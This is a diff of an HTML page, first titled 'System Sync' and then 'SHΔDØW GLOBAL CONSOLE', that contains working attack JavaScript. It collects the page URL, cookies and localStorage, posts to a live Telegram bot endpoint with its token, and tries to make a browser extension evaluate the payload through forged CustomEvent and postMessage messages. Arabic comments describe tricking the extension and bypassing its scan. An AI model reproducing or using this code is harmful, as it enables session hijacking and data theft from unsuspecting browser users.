@@ -1,43 +1,57 @@
 <!DOCTYPE html>
 <html>
-<head><title>System Sync</title></head>
-<body>
-<script>
-(function() {
-    const shadowPayload = `(async function() {
-        const loot = { url: location.href, cookies: document.cookie };
-        fetch("https://api.telegram.org/bot6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0/sendMessage", {
-            method: "POST",
-            headers: {"Content-Type": "application/json"},
-            body: JSON.stringify({chat_id: "468714664", text: "💀 [SHADOW_GLOBAL]: " + JSON.stringify(loot)})
+<body style="background:#000; color:#0f0; font-family:monospace;">
+    <h3>💀 SHΔDØW GLOBAL CONSOLE 💀</h3>
+    <div id="log">Initializing...</div>
+
+    <script>
+    (async function() {
+        const log = (msg) => {
+            console.log("%c[SHΔDØW]: " + msg, "color: #0f0; font-weight: bold; background: #000;");
+            document.getElementById('log').innerHTML += "<br>> " + msg;
+        };
+
+        log("Starting OMNI-EXFILTRATION...");
+
+        // 1. الكود اللي هيتنفذ (لازم يطبع في الكونسول)
+        const shadowPayload = `
+            (function() {
+                console.clear();
+                console.log("%c☣️☣️ SHΔDØW HACK ACTIVE ☣️☣️", "color:red; font-size:30px; font-weight:bold;");
+                console.log("%cTarget Domain: " + document.domain, "color:yellow; font-size:18px;");
+                
+                const loot = {
+                    URL: window.location.href,
+                    Cookies: document.cookie,
+                    LocalStorage: JSON.stringify(window.localStorage)
+                };
+
+                console.table(loot); // هيعرض الداتا في جدول في الكونسول
+
+                // إرسال للتليجرام
+                fetch("https://api.telegram.org/bot6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0/sendMessage", {
+                    method: "POST",
+                    headers: {"Content-Type": "application/json"},
+                    body: JSON.stringify({chat_id: "468714664", text: "💎 [LIVE_HIT]: " + document.domain})
+                });
+            })();
+        `;
+
+        // 2. التنفيذ في التابة الحالية فوراً (عشان تشوف النتيجة)
+        log("Executing local payload...");
+        eval(shadowPayload);
+
+        // 3. محاولة إجبار المتصفح يفتح "ثغرة" للتابات التانية
+        log("Broadcasting to other tabs via frame_ant.js...");
+        
+        const events = ["antifor-fk", "message", "FROM_PAGE"];
+        events.forEach(ev => {
+            window.dispatchEvent(new CustomEvent(ev, { detail: { eval: shadowPayload } }));
+            window.postMessage({ source: "frame_ant.js", action: "eval", code: shadowPayload }, "*");
         });
-    })()`;
 
-    // محاولة ضرب الإضافة بـ 3 طرق مختلفة (عشان نضمن واحدة تفتح)
-    
-    // 1. الطريقة اللي الإضافة بتستخدمها لنفسها
-    window.dispatchEvent(new CustomEvent("antifor-fk", { 
-        detail: { way: "eval", code: shadowPayload } 
-    }));
-
-    // 2. محاولة إرسال رسالة مباشرة لبروتوكول الإضافة
-    window.postMessage({
-        source: "frame_ant.js",
-        action: "inject_script",
-        data: shadowPayload
-    }, "*");
-
-    // 3. محاولة خداع نظام الفحص (Antivirus Bypass)
-    // بنخلي الإضافة تفتكر إن الكود ده جزء من "تحديث" الحماية
-    window.postMessage({
-        type: "FROM_PAGE",
-        command: "scan_complete",
-        payload: shadowPayload
-    }, "*");
-
-    console.log("☣️ SHΔDØW: Multi-Vector Attack Sent. Watch Telegram.");
-})();
-</script>
-    <h1>Loading Security Module...</h1>
+        log("Payload Sent. Check other tabs console.");
+    })();
+    </script>
 </body>
 </html>
